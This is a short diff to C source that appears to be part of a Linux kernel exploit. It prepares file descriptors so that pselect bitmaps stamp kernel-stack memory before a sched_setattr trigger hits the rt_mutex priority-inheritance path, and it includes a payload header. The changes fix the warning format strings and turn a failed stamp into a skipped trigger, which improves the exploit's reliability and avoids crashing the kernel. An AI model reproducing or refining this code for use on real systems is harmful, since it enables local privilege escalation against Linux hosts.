@@ -18,12 +18,14 @@
 #include <sys/syscall.h>
 
 #include "utils.h"
+#include "exp64/payload.h"
 
 #ifndef pr_debug
 #define pr_debug(fmt, ...) ((void)0)
 #endif
 
 extern atomic_int g_consumer_go;
+extern atomic_int g_stamp_failed;
 
 /* FDS_BYTES(320) = 40 bytes per bitmap; 6 * 40 = 240 <= sizeof(stack_fds) */
 #define PSELECT_NFDS       320
@@ -73,7 +75,7 @@ static int stamp_fds_prepare(void) {
      * we need is "these fds are open and poll() reports nothing". */
     int p[2];
     if (pipe(p) != 0) {
-        pr_warning("stamp_fds: pipe failed errno=\n", errno);
+        pr_warning("stamp_fds: pipe failed errno=%d\n", errno);
         return 0;
     }
     /* one page is plenty: the pipe is never read or written */
@@ -82,7 +84,7 @@ static int stamp_fds_prepare(void) {
     int keep = fcntl(p[1], F_DUPFD, STAMP_WR_FD_MIN);
     close(p[1]);
     if (keep < STAMP_WR_FD_MIN) {
-        pr_warning("stamp_fds: F_DUPFD failed errno=\n", errno);
+        pr_warning("stamp_fds: F_DUPFD failed errno=%d\n", errno);
         close(p[0]);
         return 0;
     }
@@ -90,9 +92,10 @@ static int stamp_fds_prepare(void) {
     for (int i = 0; i < STAMP_FD_COUNT; i++) {
         int target = STAMP_FD_FIRST + i;
         if (dup2(p[0], target) < 0) {
-            pr_warning("stamp_fds: dup2 ->\n", errno);
-            pr_warning("stamp_fds: dup2 %d->%d errno=\n", p[0], target,
-                       errno);
+            pr_warning("stamp_fds: dup2 %d->%d errno=%d\n", p[0], target, errno);
+            if (p[0] < STAMP_FD_FIRST || p[0] > STAMP_FD_LAST) {
+                close(p[0]);
+            }
             return 0;
         }
     }
@@ -112,8 +115,13 @@ void do_stamp_stack(uint64_t *buf) {
     struct timespec ts;
 
     if (!stamp_fds_prepare()) {
-        /* a fresh child retries with the correct fd layout */
-        _exit(1);
+        /* The fd layout did not match, so the waiter fields were never
+         * stamped.  Firing sched_setattr here would walk uninitialised
+         * kernel-stack memory (the rt_mutex_adjust_prio_chain panic).
+         * Fail this attempt instead: consumer checks g_stamp_failed and
+         * skips the trigger, main still runs pi_cleanup_self(). */
+        atomic_store(&g_stamp_failed, 1);
+        return;
     }
 
     memset(wfds, 0, sizeof(wfds));
